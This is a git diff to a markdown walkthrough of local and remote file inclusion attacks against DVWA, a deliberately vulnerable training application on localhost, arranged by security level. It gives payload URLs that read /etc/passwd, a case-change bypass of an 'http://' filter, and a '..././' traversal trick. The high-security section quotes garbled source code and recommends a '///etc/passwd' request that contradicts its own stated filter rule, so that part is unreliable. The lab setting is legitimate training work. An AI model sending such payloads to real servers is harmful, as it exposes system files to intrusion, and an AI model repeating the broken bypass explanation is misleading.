@@ -76,7 +76,7 @@ $ file = $_GET['page'];
 If we try:
 
 ```
-http://localhost/DVWA-master/vulnerabilities/lfi/?file=../../../../../../cat/passwd
+http://localhost/DVWA-master/vulnerabilities/lfi/?file=../../../../../../etc/passwd
 ```
 
 We will see a list of users.
@@ -86,7 +86,59 @@ We will see a list of users.
 
 * **RFI**
 
+If we take a look at the source code, we see that there are some filters:
+
+```
+$file = str_replace(array("http://", "https://"), "", $file);
+```
+
+This filter is blocking RFI. To bypass it, we can try uppercase letters.
+
+```
+http://localhost/DVWA-master/vulnerabilities/lfi/?file=HTTP://www.google.com
+```
+
+
 * **LFI**
+
+We also see this line of code in the source code:
+
+```
+$file = str_replace(array("../", "..\"), "", $file);
+```
+
+which means, does not include ../ (linux) and ..\ (windows). However, LFI can still be achieved by:
+
+```
+http://localhost/DVWA-master/vulnerabilities/lfi/?file=..././..././.../robots.txt
+```
+
+**High Security**
+
+* **RFI**
+
+Does not work for RFI.
+
+* **LFI**
+
+LFI can be achieved by using a wrapper (///). We can see the following line of code in the SC:
+
+```
+filter = if(!fnmatch("file", $file) && file !="include.php")
+```
+
+This line means that the filename has to start with "file" or needs to be "include.php".
+So, if we try:
+
+```
+http://localhost/DVWA-master/vulnerabilities/lfi/?file=///etc/passwd
+```
+
+it should show the users in the system.
+
+
+# How to evolve a LFI to a RCE
+
 # Resources
 * https://www.getastra.com/blog/cms/your-guide-to-defending-against-lfi-and-rfi-attacks/
 * https://www.owasp.org/index.php/Testing_for_Local_File_Inclusion
